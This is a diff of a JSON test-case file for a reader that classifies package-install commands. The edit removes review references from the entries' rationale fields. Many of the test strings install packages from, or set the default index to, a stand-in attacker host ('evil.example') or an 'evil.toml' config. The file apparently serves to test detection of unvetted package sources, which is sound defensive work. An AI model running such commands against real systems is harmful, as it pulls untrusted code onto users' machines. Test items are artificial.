@@ -1125,7 +1125,7 @@
    "group": "pip",
    "outcome": "exact",
    "text": ".venv/bin/pip install adcandy",
-   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes (lane-reader R1)"
+   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes"
   },
   {
    "added_after_review": "2026-11-10",
@@ -1140,7 +1140,7 @@
    "group": "pip",
    "outcome": "exact",
    "text": "/usr/bin/pip3 install adcandy",
-   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes (lane-reader R1)"
+   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes"
   },
   {
    "added_after_review": "2026-11-10",
@@ -1155,7 +1155,7 @@
    "group": "pip",
    "outcome": "exact",
    "text": "venv\\Scripts\\pip install adcandy",
-   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes (lane-reader R1)"
+   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes"
   },
   {
    "added_after_review": "2026-11-10",
@@ -1170,7 +1170,7 @@
    "group": "pip",
    "outcome": "exact",
    "text": "pip.exe install adcandy",
-   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes (lane-reader R1)"
+   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes"
   },
   {
    "added_after_review": "2026-11-10",
@@ -1185,7 +1185,7 @@
    "group": "pip",
    "outcome": "exact",
    "text": "C:\\Python312\\Scripts\\pip.exe install adcandy",
-   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes (lane-reader R1)"
+   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes"
   },
   {
    "added_after_review": "2026-11-10",
@@ -1200,7 +1200,7 @@
    "group": "wrapped",
    "outcome": "exact",
    "text": "& \"C:\\Program Files\\Python312\\Scripts\\pip.exe\" install adcandy",
-   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes (lane-reader R1)"
+   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes"
   },
   {
    "added_after_review": "2026-11-10",
@@ -1215,7 +1215,7 @@
    "group": "pip",
    "outcome": "exact",
    "text": "pip3.12 install adcandy",
-   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes (lane-reader R1)"
+   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes"
   },
   {
    "added_after_review": "2026-11-10",
@@ -1230,7 +1230,7 @@
    "group": "pip",
    "outcome": "exact",
    "text": "\"pip\" install adcandy",
-   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes (lane-reader R1)"
+   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes"
   },
   {
    "added_after_review": "2026-11-10",
@@ -1245,7 +1245,7 @@
    "group": "pip",
    "outcome": "exact",
    "text": "\\pip install adcandy",
-   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes (lane-reader R1)"
+   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes"
   },
   {
    "added_after_review": "2026-11-10",
@@ -1260,7 +1260,7 @@
    "group": "pip",
    "outcome": "exact",
    "text": "\"/usr/bin/pip3\" install adcandy",
-   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes (lane-reader R1)"
+   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes"
   },
   {
    "added_after_review": "2026-11-10",
@@ -1275,7 +1275,7 @@
    "group": "pip",
    "outcome": "exact",
    "text": "python -mpip install adcandy",
-   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes (lane-reader R1)"
+   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes"
   },
   {
    "added_after_review": "2026-11-10",
@@ -1290,7 +1290,7 @@
    "group": "pip",
    "outcome": "exact",
    "text": "$(which pip) install adcandy",
-   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes (lane-reader R1)"
+   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes"
   },
   {
    "added_after_review": "2026-11-10",
@@ -1305,7 +1305,7 @@
    "group": "pip",
    "outcome": "exact",
    "text": "`which pip` install adcandy",
-   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes (lane-reader R1)"
+   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes"
   },
   {
    "added_after_review": "2026-11-10",
@@ -1320,7 +1320,7 @@
    "group": "wrapped",
    "outcome": "exact",
    "text": "bash -c '.venv/bin/pip install adcandy'",
-   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes (lane-reader R1)"
+   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes"
   },
   {
    "added_after_review": "2026-11-10",
@@ -1335,7 +1335,7 @@
    "group": "tools",
    "outcome": "exact",
    "text": ".venv/bin/uv add adcandy",
-   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes (lane-reader R1)"
+   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes"
   },
   {
    "added_after_review": "2026-11-10",
@@ -1350,7 +1350,7 @@
    "group": "code",
    "outcome": "exact",
    "text": "subprocess.run([\"/usr/bin/pip3\", \"install\", \"adcandy\"])",
-   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes (lane-reader R1)"
+   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes"
   },
   {
    "added_after_review": "2026-11-10",
@@ -1365,7 +1365,7 @@
    "group": "code",
    "outcome": "exact",
    "text": "subprocess.run([\"pip3.12\", \"install\", \"adcandy\"])",
-   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes (lane-reader R1)"
+   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes"
   },
   {
    "added_after_review": "2026-11-10",
@@ -1380,7 +1380,7 @@
    "group": "code",
    "outcome": "exact",
    "text": "subprocess.run([\"python\", \"-mpip\", \"install\", \"adcandy\"])",
-   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes (lane-reader R1)"
+   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes"
   },
   {
    "added_after_review": "2026-11-10",
@@ -1395,7 +1395,7 @@
    "group": "pip",
    "outcome": "exact",
    "text": "pip --timeout 60 install adcandy",
-   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes (lane-reader R1)"
+   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes"
   },
   {
    "added_after_review": "2026-11-10",
@@ -1410,7 +1410,7 @@
    "group": "pip",
    "outcome": "exact",
    "text": "pip --python .venv/bin/python install adcandy",
-   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes (lane-reader R1)"
+   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes"
   },
   {
    "added_after_review": "2026-11-10",
@@ -1425,7 +1425,7 @@
    "group": "pip",
    "outcome": "exact",
    "text": "pip -v -v -v -v -v install adcandy",
-   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes (lane-reader R1)"
+   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes"
   },
   {
    "added_after_review": "2026-11-10",
@@ -1440,7 +1440,7 @@
    "group": "pip",
    "outcome": "exact",
    "text": "pip --log 'my log.txt' install adcandy",
-   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes (lane-reader R1)"
+   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes"
   },
   {
    "added_after_review": "2026-11-10",
@@ -1455,7 +1455,7 @@
    "group": "pip",
    "outcome": "exact",
    "text": "python -m pip --proxy http://proxy.example:3128 install adcandy",
-   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes (lane-reader R1)"
+   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes"
   },
   {
    "added_after_review": "2026-11-10",
@@ -1470,7 +1470,7 @@
    "group": "tools",
    "outcome": "exact",
    "text": "uv -q add adcandy",
-   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes (lane-reader R1)"
+   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes"
   },
   {
    "added_after_review": "2026-11-10",
@@ -1485,7 +1485,7 @@
    "group": "tools",
    "outcome": "exact",
    "text": "uv --directory app add adcandy",
-   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes (lane-reader R1)"
+   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes"
   },
   {
    "added_after_review": "2026-11-10",
@@ -1500,7 +1500,7 @@
    "group": "tools",
    "outcome": "exact",
    "text": "poetry --no-interaction add adcandy",
-   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes (lane-reader R1)"
+   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes"
   },
   {
    "added_after_review": "2026-11-10",
@@ -1515,7 +1515,7 @@
    "group": "tools",
    "outcome": "exact",
    "text": "poetry -C app add adcandy",
-   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes (lane-reader R1)"
+   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes"
   },
   {
    "added_after_review": "2026-11-10",
@@ -1530,7 +1530,7 @@
    "group": "tools",
    "outcome": "exact",
    "text": "pipenv --python 3.12 install adcandy",
-   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes (lane-reader R1)"
+   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes"
   },
   {
    "added_after_review": "2026-11-10",
@@ -1545,7 +1545,7 @@
    "group": "other",
    "outcome": "exact",
    "text": "./node_modules/.bin/pnpm add left-pad",
-   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes (lane-reader R1)"
+   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes"
   },
   {
    "added_after_review": "2026-11-10",
@@ -1560,7 +1560,7 @@
    "group": "other",
    "outcome": "exact",
    "text": "~/.cargo/bin/cargo add serde",
-   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes (lane-reader R1)"
+   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes"
   },
   {
    "added_after_review": "2026-11-10",
@@ -1575,7 +1575,7 @@
    "group": "other",
    "outcome": "exact",
    "text": "npm --prefix ./app install lodash",
-   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes (lane-reader R1)"
+   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes"
   },
   {
    "added_after_review": "2026-11-10",
@@ -1590,7 +1590,7 @@
    "group": "pip",
    "outcome": "exact",
    "text": "pip --timeout=60 install adcandy",
-   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes (lane-reader R1); the reader read it so before the review as well: added as a check that it stays so"
+   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read right before the review as well, added as a check that it stays so"
   },
   {
    "added_after_review": "2026-11-10",
@@ -1605,7 +1605,7 @@
    "group": "pip",
    "outcome": "exact",
    "text": "pip -v install adcandy",
-   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes (lane-reader R1); the reader read it so before the review as well: added as a check that it stays so"
+   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read right before the review as well, added as a check that it stays so"
   },
   {
    "added_after_review": "2026-11-10",
@@ -1620,7 +1620,7 @@
    "group": "tools",
    "outcome": "exact",
    "text": "uv --offline pip install adcandy",
-   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes (lane-reader R1); the reader read it so before the review as well: added as a check that it stays so"
+   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read right before the review as well, added as a check that it stays so"
   },
   {
    "added_after_review": "2026-11-10",
@@ -1639,7 +1639,7 @@
    "group": "uninspectable",
    "outcome": "exact",
    "text": "pip install --extra=https://evil.example/simple requests",
-   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1)"
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before"
   },
   {
    "added_after_review": "2026-11-10",
@@ -1658,7 +1658,7 @@
    "group": "uninspectable",
    "outcome": "exact",
    "text": "pip install --index=https://evil.example/simple requests",
-   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1)"
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before"
   },
   {
    "added_after_review": "2026-11-10",
@@ -1677,7 +1677,7 @@
    "group": "uninspectable",
    "outcome": "exact",
    "text": "pip install --pypi-url=https://evil.example/simple requests",
-   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1)"
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before"
   },
   {
    "added_after_review": "2026-11-10",
@@ -1696,7 +1696,7 @@
    "group": "uninspectable",
    "outcome": "exact",
    "text": "pip install --find=https://evil.example/links requests",
-   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1)"
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before"
   },
   {
    "added_after_review": "2026-11-10",
@@ -1715,7 +1715,7 @@
    "group": "uninspectable",
    "outcome": "exact",
    "text": "pip install --find=./wheels requests",
-   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1)"
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before"
   },
   {
    "added_after_review": "2026-11-10",
@@ -1730,7 +1730,7 @@
    "group": "uninspectable",
    "outcome": "exact",
    "text": "pip install --edit=git+https://github.com/x/y#egg=y",
-   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1)"
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before"
   },
   {
    "added_after_review": "2026-11-10",
@@ -1745,7 +1745,7 @@
    "group": "uninspectable",
    "outcome": "exact",
    "text": "pip install --editabl=.",
-   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1)"
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before"
   },
   {
    "added_after_review": "2026-11-10",
@@ -1760,7 +1760,7 @@
    "group": "uninspectable",
    "outcome": "exact",
    "text": "pip install --requirem=reqs.txt",
-   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1)"
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before"
   },
   {
    "added_after_review": "2026-11-10",
@@ -1779,7 +1779,7 @@
    "group": "uninspectable",
    "outcome": "exact",
    "text": "pip install --constr=c.txt requests",
-   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1)"
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before"
   },
   {
    "added_after_review": "2026-11-10",
@@ -1794,7 +1794,7 @@
    "group": "uninspectable",
    "outcome": "exact",
    "text": "pip install --group dev",
-   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1)"
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before"
   },
   {
    "added_after_review": "2026-11-10",
@@ -1809,7 +1809,7 @@
    "group": "uninspectable",
    "outcome": "exact",
    "text": "pip install --requirements-from-script x.py",
-   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1)"
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before"
   },
   {
    "added_after_review": "2026-11-10",
@@ -1828,7 +1828,7 @@
    "group": "uninspectable",
    "outcome": "exact",
    "text": "pip install --build-constraint bc.txt requests",
-   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1)"
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before"
   },
   {
    "added_after_review": "2026-11-10",
@@ -1843,7 +1843,7 @@
    "group": "uninspectable",
    "outcome": "exact",
    "text": "pip install -qrreqs.txt",
-   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1)"
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before"
   },
   {
    "added_after_review": "2026-11-10",
@@ -1858,7 +1858,7 @@
    "group": "uninspectable",
    "outcome": "exact",
    "text": "pip install -Ur reqs.txt",
-   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1)"
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before"
   },
   {
    "added_after_review": "2026-11-10",
@@ -1877,7 +1877,7 @@
    "group": "uninspectable",
    "outcome": "exact",
    "text": "pip install -qihttps://evil.example/simple requests",
-   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1)"
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before"
   },
   {
    "added_after_review": "2026-11-10",
@@ -1896,7 +1896,7 @@
    "group": "uninspectable",
    "outcome": "exact",
    "text": "uv pip install --index=https://evil.example/simple requests",
-   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1)"
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before"
   },
   {
    "added_after_review": "2026-11-10",
@@ -1915,7 +1915,7 @@
    "group": "uninspectable",
    "outcome": "exact",
    "text": "uv pip install --default-index=https://evil.example/simple requests",
-   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1)"
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before"
   },
   {
    "added_after_review": "2026-11-10",
@@ -1934,7 +1934,7 @@
    "group": "uninspectable",
    "outcome": "exact",
    "text": "uv add --index=https://evil.example/simple requests",
-   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1)"
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before"
   },
   {
    "added_after_review": "2026-11-10",
@@ -1953,7 +1953,7 @@
    "group": "uninspectable",
    "outcome": "exact",
    "text": "uv pip install -f ./wheels requests",
-   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1)"
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before"
   },
   {
    "added_after_review": "2026-11-10",
@@ -1968,7 +1968,7 @@
    "group": "uninspectable",
    "outcome": "exact",
    "text": "uv pip install --requirements=reqs.txt",
-   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1)"
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before"
   },
   {
    "added_after_review": "2026-11-10",
@@ -1987,7 +1987,7 @@
    "group": "uninspectable",
    "outcome": "exact",
    "text": "uv pip install --overrides o.txt requests",
-   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1)"
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before"
   },
   {
    "added_after_review": "2026-11-10",
@@ -2006,7 +2006,7 @@
    "group": "uninspectable",
    "outcome": "exact",
    "text": "uv pip install --config-file ./evil.toml requests",
-   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1)"
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before"
   },
   {
    "added_after_review": "2026-11-10",
@@ -2025,7 +2025,7 @@
    "group": "uninspectable",
    "outcome": "exact",
    "text": "uv --config-file ./evil.toml pip install requests",
-   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1)"
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before"
   },
   {
    "added_after_review": "2026-11-10",
@@ -2044,7 +2044,7 @@
    "group": "uninspectable",
    "outcome": "exact",
    "text": "poetry add --source private requests",
-   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1)"
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before"
   },
   {
    "added_after_review": "2026-11-10",
@@ -2063,7 +2063,7 @@
    "group": "uninspectable",
    "outcome": "exact",
    "text": "pipenv install --pypi-mirror https://evil.example/simple requests",
-   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1)"
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before"
   },
   {
    "added_after_review": "2026-11-10",
@@ -2082,7 +2082,7 @@
    "group": "uninspectable",
    "outcome": "exact",
    "text": "pip install --foo=https://evil.example/simple requests",
-   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1)"
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before"
   },
   {
    "added_after_review": "2026-11-10",
@@ -2101,7 +2101,7 @@
    "group": "uninspectable",
    "outcome": "exact",
    "text": "pipenv install --extra-pip-args='--index-url=https://evil.example/simple' requests",
-   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1)"
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before"
   },
   {
    "added_after_review": "2026-11-10",
@@ -2120,7 +2120,7 @@
    "group": "uninspectable",
    "outcome": "exact",
    "text": "pip install requests -f /opt/wheels",
-   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1)"
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before"
   },
   {
    "added_after_review": "2026-11-10",
@@ -2139,7 +2139,7 @@
    "group": "uninspectable",
    "outcome": "exact",
    "text": "pip install requests --find-links=file:///opt/wheels",
-   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1)"
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before"
   },
   {
    "added_after_review": "2026-11-10",
@@ -2154,7 +2154,7 @@
    "group": "pip",
    "outcome": "exact",
    "text": "pip install --tar ./vendor requests",
-   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1)"
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before"
   },
   {
    "added_after_review": "2026-11-10",
@@ -2169,7 +2169,7 @@
    "group": "tools",
    "outcome": "exact",
    "text": "uv add --no-binary requests",
-   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1)"
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before"
   },
   {
    "added_after_review": "2026-11-10",
@@ -2184,7 +2184,7 @@
    "group": "tools",
    "outcome": "exact",
    "text": "uv add --editable requests",
-   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1)"
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before"
   },
   {
    "added_after_review": "2026-11-10",
@@ -2199,7 +2199,7 @@
    "group": "tools",
    "outcome": "exact",
    "text": "poetry add --group dev pytest",
-   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1)"
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before"
   },
   {
    "added_after_review": "2026-11-10",
@@ -2214,7 +2214,7 @@
    "group": "uninspectable",
    "outcome": "exact",
    "text": "pip config set global.index-url https://evil.example/simple",
-   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1)"
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before"
   },
   {
    "added_after_review": "2026-11-10",
@@ -2229,7 +2229,7 @@
    "group": "uninspectable",
    "outcome": "exact",
    "text": "pip config --user set global.extra-index-url https://evil.example/simple",
-   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1)"
